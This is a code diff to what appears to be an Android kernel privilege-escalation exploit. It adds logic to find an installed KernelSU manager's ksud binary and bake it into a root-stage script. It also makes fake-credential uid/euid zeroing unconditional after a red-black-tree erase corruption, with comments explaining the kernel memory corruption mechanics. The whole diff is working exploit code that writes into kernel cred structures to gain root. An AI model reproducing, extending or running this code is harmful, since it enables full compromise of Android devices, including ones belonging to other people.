@@ -2403,6 +2403,76 @@ static void write_ksu_script_samsung(void)
     (void)chmod("/data/local/tmp/ksu_stage.sh", 0755);
 }
 
+/*
+ * Manager packages the generic late-load stage prefers, in priority order.
+ * Keep in sync with the PKGS assignment in write_ksu_script().
+ */
+static const char *const KSU_MANAGER_PACKAGES[] = {
+    "me.weishu.kernelsu",
+    "com.rifsxd.ksunext",
+    "com.sukisu.ultra",
+    "com.resukisu.resukisu", /* ReSukiSU, renamed to BakaSU */
+    NULL
+};
+
+/*
+ * Resolve the first installed manager's ksud while the process is still the
+ * launching shell user.  The fake-cred worker wakes with a negative real uid
+ * (the high half of a kernel pointer), so pm cannot run there and /data/app
+ * cannot be listed; baking the answer into the stage script is what lets a
+ * manager be found at all.
+ *
+ * Returns 1 and fills the buffers on success.
+ */
+static int resolve_ksu_manager(char *pkg, size_t pkg_len,
+                               char *ksud, size_t ksud_len,
+                               char *apk, size_t apk_len)
+{
+    char cmd[192];
+    char line[512];
+
+    for (int i = 0; KSU_MANAGER_PACKAGES[i]; i++)
+    {
+        snprintf(cmd, sizeof(cmd),
+                 "/system/bin/cmd package path %s 2>/dev/null",
+                 KSU_MANAGER_PACKAGES[i]);
+        FILE *fp = popen(cmd, "r");
+        if (!fp)
+            continue;
+        line[0] = '\0';
+        (void)!fgets(line, sizeof(line), fp);
+        pclose(fp);
+        char *nl = strchr(line, '\n');
+        if (nl)
+            *nl = '\0';
+        char *path = strchr(line, ':');
+        path = path ? path + 1 : line;
+        if (!*path)
+            continue;
+
+        char dir[512];
+        snprintf(dir, sizeof(dir), "%s", path);
+        char *slash = strrchr(dir, '/');
+        if (!slash)
+            continue;
+        *slash = '\0';
+
+        char lib[512];
+        snprintf(lib, sizeof(lib), "%s/lib/arm64/libksud.so", dir);
+        if (access(lib, X_OK) != 0)
+        {
+            snprintf(lib, sizeof(lib), "%s/lib/arm64-v8a/libksud.so", dir);
+            if (access(lib, X_OK) != 0)
+                continue;
+        }
+        snprintf(pkg, pkg_len, "%s", KSU_MANAGER_PACKAGES[i]);
+        snprintf(ksud, ksud_len, "%s", lib);
+        snprintf(apk, apk_len, "%s", path);
+        return 1;
+    }
+    return 0;
+}
+
 /* GhostLock's final stage, reduced to its root-child handoff. */
 static void write_ksu_script(void)
 {
@@ -2421,9 +2491,9 @@ static void write_ksu_script(void)
         "PKGS='me.weishu.kernelsu com.rifsxd.ksunext com.sukisu.ultra "
         "com.resukisu.resukisu'\n";
     static const char script_tail[] =
-        "KSUD=''\n"
-        "PKG=''\n"
-        "APK=''\n"
+        "KSUD=${KSUD:-}\n"
+        "PKG=${PKG:-}\n"
+        "APK=${APK:-}\n"
         "lib_for() {\n"
         "  d=$(dirname \"$1\")\n"
         "  for c in \"$d/lib/arm64/libksud.so\" "
@@ -2589,6 +2659,19 @@ static void write_ksu_script(void)
     (void)!write(fd, "KMI=", 4);
     (void)!write(fd, g_cfg.ksu_kmi, strlen(g_cfg.ksu_kmi));
     (void)!write(fd, "\n", 1);
+    {
+        char mgr_pkg[96], mgr_ksud[512], mgr_apk[512];
+        if (resolve_ksu_manager(mgr_pkg, sizeof(mgr_pkg),
+                                mgr_ksud, sizeof(mgr_ksud),
+                                mgr_apk, sizeof(mgr_apk)))
+        {
+            char hint[1200];
+            snprintf(hint, sizeof(hint),
+                     "KSUD='%s'\nPKG='%s'\nAPK='%s'\n",
+                     mgr_ksud, mgr_pkg, mgr_apk);
+            (void)!write(fd, hint, strlen(hint));
+        }
+    }
     write_runtime_env(fd);
     (void)!write(fd, script_tail, sizeof(script_tail) - 1);
     close(fd);
@@ -4341,18 +4424,20 @@ int main(int argc, char **argv)
             stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
                         "panic_on_warn", raw, NULL))
             park_forever("panic_on_warn write failed");
-        if (g_samsung_stage)
-        {
-            /*
-             * SamTimer repairs uid/euid after the erase.  The conf-driven
-             * fake-cred payload already zeroes both, but the repair is cheap
-             * and keeps the Samsung path identical to the tested chain.
-             */
-            if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
-                park_forever("fake uid fix failed");
-            if (stage_write(fc.A + CRED_EUID_OFF, 0, "fake_euid", raw, NULL))
-                park_forever("fake euid fix failed");
-        }
+        /*
+         * rb_erase finishes with rb_set_parent_color(child, parent, RB_BLACK),
+         * which stores parent|1 into the fake cred's first 8 bytes.  usage
+         * takes the low half; uid takes the high half, i.e. the high 32 bits
+         * of a kernel address (0xffffff80/0xffffff88, read back as a negative
+         * uid).  SamTimer has always repaired uid/euid after the erase; do it
+         * on every fake-cred path, because a non-zero uid turns the worker's
+         * execve() into a setuid transition and cap_bprm then intersects the
+         * permitted set with the stale one.
+         */
+        if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
+            park_forever("fake uid fix failed");
+        if (stage_write(fc.A + CRED_EUID_OFF, 0, "fake_euid", raw, NULL))
+            park_forever("fake euid fix failed");
     }
     logf("[+] cred writes landed, waking child\n");
 
